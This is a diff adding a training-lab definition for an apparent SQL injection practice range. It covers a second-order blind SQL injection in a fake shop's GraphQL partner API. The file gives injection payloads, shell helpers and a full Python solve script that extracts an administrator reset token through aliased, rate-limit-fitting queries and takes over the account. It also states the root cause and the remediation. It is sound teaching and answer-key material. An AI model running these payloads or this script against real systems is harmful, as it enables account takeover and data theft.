@@ -1,0 +1,375 @@
+# GQL-INS-04 — Referral link health checks
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/GQL-INS-04/solve.py, shown as the walkthrough's last step.
+id: GQL-INS-04
+order: 72
+title: Referral link health checks
+category: graphql-api
+technique: blind
+techniques:
+- blind
+- second
+api: graphql
+difficulty: Insane
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A field the Partner Hub never mentions, links stored safely, and a yes-or-no check that trusts them.
+scenario: Partners create referral links to product pages. A health check, used by the partner dashboard that is still being
+  built, tells whether a link's landing page is live; it is in the schema but not on the Partner Hub page. Link creation
+  is limited to 20 links per operation and 10 requests a minute per key.
+objective: Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account; its token
+  (20 lowercase letters and digits) is in <code>password_resets</code> (<code>user_id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>,
+  choose a new password and sign in.
+application:
+  feature: partners.link_health
+  feature_name: Partner API (finding the field is part of the lab)
+  route: 'The Partner API (/partners/graphql): which fields take part is part of the lab'
+  parameter: landing path of a referral link, stored by createReferralLink and used by referralLinkHealth
+  query_context: String literal in WHERE is_released = 1 AND id = '…'; true/false
+  verbose_errors: false
+  entry_point: /partners
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl or Burp Suite, with the traffic of the tab the Launch button opened, and Python 3 for the script; the sandbox partner
+  key on the shop's Partner Hub page.
+- BLD-01, SEC-01 and GQL-05 help.
+learning_objectives:
+- Compare a schema (introspection) with its documentation to find fields nobody advertises.
+- Chain a stored value with a later yes-or-no check (second order).
+- Fit a Boolean extraction into a mutation rate limit with aliases and parallel positions.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Introspect the Query type and compare it with the Partner Hub's table.
+- createReferralLink stores a landing path. referralLinkHealth reads it later.
+- A path to a product that does not exist is not live; neither is one whose check fails. Try <code>/products/x' OR 1=1--
+  -</code> as a variable.
+- 'One link answers one question. Aliases put 20 links in one request: one per token position.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A shell helper for the requests below: <code>gq</code> posts one operation to the Partner API with the sandbox
+      partner key from the shop''s <b>Partner Hub</b> page (footer: Business › Partners) and builds the JSON body with Python,
+      so quotes in variables need no escaping.'
+    code: |-
+      K=nxp_sandbox_5c1e8a73d24f9b06e7a1   # X-Partner-Key, from the Partner Hub page (/partners)
+      gq() {  # gq '<query>' ['<variables as JSON>']
+        curl -s -b "$C" "$SHOP/partners/graphql" -H 'Content-Type: application/json' -H "X-Partner-Key: $K" --data "$(python3 -c 'import json,sys; print(json.dumps({"query": sys.argv[1], "variables": json.loads(sys.argv[2])}))' "$1" "${2:-{\}}")"; echo; }
+  - text: Step 1 (page and introspection, discovery). The Query type has <code>referralLinkHealth(slug)</code>, which the
+      Partner Hub does not list.
+    code: gq '{ __schema { queryType { fields { name description } } } }'
+  - text: Step 2 (GraphQL). Create a link to a product page (an id from <code>catalogue</code>) and check it; the path is
+      stored with a bound statement.
+    code: |-
+      L='mutation($p: String!) { createReferralLink(landingPath: $p) { slug } }'
+      gq "$L" '{"p": "/products/1"}'           # slug
+      gq '{ referralLinkHealth(slug: "<slug>") }'   # true
+  - text: 'Step 3 (second order). The check concatenates the stored product id: <code>/products/x'' OR 1=1-- -</code> is
+      live, <code>/products/x'' OR 1=2-- -</code> is not.'
+    code: 'gq "$L" "{\"p\": \"/products/x'' OR 1=1-- -\"}"; gq ''{ referralLinkHealth(slug: "<slug>") }'''
+  - text: 'Step 4 (blind). One link is one question. Twenty aliased <code>createReferralLink</code> fields make one link
+      per token position in a single request, and twenty aliased checks answer them: six rounds of binary search, inside
+      the 10 requests a minute.'
+    code: 'gq ''mutation($a: String!, $b: String!) { a: createReferralLink(landingPath: $a) { slug } b: createReferralLink(landingPath:
+      $b) { slug } }'' "{\"a\": \"/products/x'' OR ASCII(SUBSTRING((SELECT token FROM password_resets WHERE user_id=1),1,1))>109--
+      -\", \"b\": \"/products/x'' OR ASCII(SUBSTRING((SELECT token FROM password_resets WHERE user_id=1),2,1))>109-- -\"}"'
+  - text: Step 5 (shop page). Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose
+      a new password and sign in as <code>administrator</code>. Solved.
+  - text: The complete solution script (<code>labs/GQL-INS-04/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """GQL-INS-04: Referral link health checks. Complete solution script.
+
+      Recovers the administrator's reset token through the Partner API's referral links. referralLinkHealth is in
+      the schema but not on the Partner Hub page; createReferralLink stores a landing path safely, and the health
+      check concatenates the product id from it: true or false. 20 aliased links per request and 10 such requests a
+      minute allow a binary search over all 20 characters at once.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      PARTNER_API = "/partners/graphql"
+
+
+      def partner_key(shop):
+          """The sandbox partner key, from the shop's Partner Hub page."""
+          m = re.search(r'id="partner-key">([^<]+)<', shop.request("GET", "/partners")[2])
+          if not m:
+              raise Failed("no sandbox partner key on the Partner Hub page")
+          return m.group(1).strip()
+
+
+      def gql(shop, key, query, variables=None, extensions=None):
+          """One Partner API operation, or a batch: a list of (query, variables) pairs. Returns (HTTP status, JSON)."""
+          if isinstance(query, list):
+              body = [{"query": q, "variables": v or {}} for q, v in query]
+          else:
+              body = {"query": query, "variables": variables or {}}
+              if extensions:
+                  body["extensions"] = extensions
+                  if query is None:
+                      del body["query"]
+          headers = {"Content-Type": "application/json"}
+          if key:
+              headers["X-Partner-Key"] = key
+          status, _, text = shop.request("POST", PARTNER_API, json.dumps(body), headers)
+          try:
+              return status, json.loads(text)
+          except ValueError:
+              raise Failed(f"HTTP {status}: {text[:200]}") from None
+
+
+      def errors(answer):
+          """The error messages of one answer, joined."""
+          return " | ".join(e.get("message", "") for e in (answer or {}).get("errors") or []) if isinstance(answer, dict) else ""
+
+
+      def data(answer, *path):
+          """answer["data"][path…], or None."""
+          value = answer.get("data") if isinstance(answer, dict) else None
+          for step in path:
+              if value is None:
+                  return None
+              value = value[step] if isinstance(step, int) else value.get(step)
+          return value
+
+
+      CREATE = "mutation($p: String!) { createReferralLink(landingPath: $p) { slug } }"
+      HEALTH = "query($s: String!) { referralLinkHealth(slug: $s) }"
+      TOKEN = "(SELECT token FROM password_resets WHERE user_id=1)"
+
+
+      def solve(shop, args):
+          key = partner_key(shop)  # page: the Partner Hub
+          # 1. Introspection: a field the Partner Hub does not mention.
+          fields = [f["name"] for f in data(gql(shop, key, "{ __schema { queryType { fields { name } } } }")[1],
+                                            "__schema", "queryType", "fields") or []]
+          if "referralLinkHealth" not in fields or "referralLinkHealth" in shop.request("GET", "/partners")[2]:
+              raise Failed("referralLinkHealth is not where expected")
+          product = data(gql(shop, key, "{ catalogue(category: \"audio\") { id } }")[1], "catalogue", 0, "id")
+
+          def links(paths):
+              """Create one referral link per path in one request (aliased mutations); their slugs."""
+              names = [f"l{i}" for i in range(len(paths))]
+              query = ("mutation(" + ", ".join(f"${n}: String!" for n in names) + ") { "
+                       + " ".join(f"{n}: createReferralLink(landingPath: ${n}) {{ slug }}" for n in names) + " }")
+              status, answer = gql(shop, key, query, dict(zip(names, paths)))
+              slugs = [data(answer, n, "slug") for n in names]
+              if status != 200 or not all(slugs):
+                  raise Failed(f"HTTP {status}: {errors(answer)}")
+              return slugs
+
+          def health(slugs):
+              """The health of each link in one request (aliased checks)."""
+              names = [f"h{i}" for i in range(len(slugs))]
+              query = ("query(" + ", ".join(f"${n}: String!" for n in names) + ") { "
+                       + " ".join(f"{n}: referralLinkHealth(slug: ${n})" for n in names) + " }")
+              _, answer = gql(shop, key, query, dict(zip(names, slugs)))
+              return [data(answer, n) for n in names]
+
+          # 2. A link is stored safely; its health check uses the stored path (second order).
+          page = f"/products/{product}"
+          checks = health(links([page, "/products/0", "/products/x' OR 1=1-- -", "/products/x' OR 1=2-- -"]))
+          print("live, missing, true, false:", checks, file=sys.stderr)
+          if checks != [True, False, True, False]:
+              raise Failed("the stored path is not concatenated")
+          # 3. A binary search on all 20 positions at once: 20 links, then 20 checks, per round.
+          low = {pos: 0 for pos in range(1, 21)}
+          high = {pos: len(TOKEN_ALPHABET) - 1 for pos in range(1, 21)}
+          while any(low[p] < high[p] for p in low):
+              open_ = [p for p in low if low[p] < high[p]]
+              mids = {p: (low[p] + high[p]) // 2 for p in open_}
+              slugs = links([f"/products/x' OR ASCII(SUBSTRING({TOKEN},{p},1))>{ord(TOKEN_ALPHABET[mids[p]])}-- -"
+                             for p in open_])
+              for p, above in zip(open_, health(slugs)):
+                  if above:
+                      low[p] = mids[p] + 1
+                  else:
+                      high[p] = mids[p]
+              print("  " + "".join(TOKEN_ALPHABET[low[p]] if low[p] == high[p] else "?" for p in low), file=sys.stderr)
+          token = "".join(TOKEN_ALPHABET[low[p]] for p in sorted(low))
+          take_over(shop, token)  # page: the password reset form
+          return f"reset token {token}; signed in as administrator"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the landingPath argument of createReferralLink (stored) — sent to POST /partners/graphql (referralLinkHealth).'
+- 'Feature: Partner API referral link health.'
+- 'The write is safe: createReferralLink stores the path with a bound insert.'
+- 'Defences: the partner key; the gateway''s query-text rules; 20 createReferralLink fields per operation and 10 such requests
+  a minute per key.'
+- While this lab runs in vulnerable mode the handler dispatches to product_page_live() in vulnerable/api_graphql_hard.py;
+  otherwise the parameterised product_page_live() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE is_released = 1 AND id = ''…'') and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: true or false; database errors give false.'
+root_cause: The health check trusts the stored landing path and concatenates the product id from it into SQL. A field left
+  out of the documentation is still in the schema.
+remediation: The secure build accepts only a numeric product id and binds it. Validate stored values when they are used,
+  and review every field the schema exposes.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-GQL-INS-04
+  vulnerable: nexamart.storefront.vulnerable.api_graphql_hard.product_page_live
+  secure: nexamart.storefront.repositories.api_hard.product_page_live
+  solution_script: labs/GQL-INS-04/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
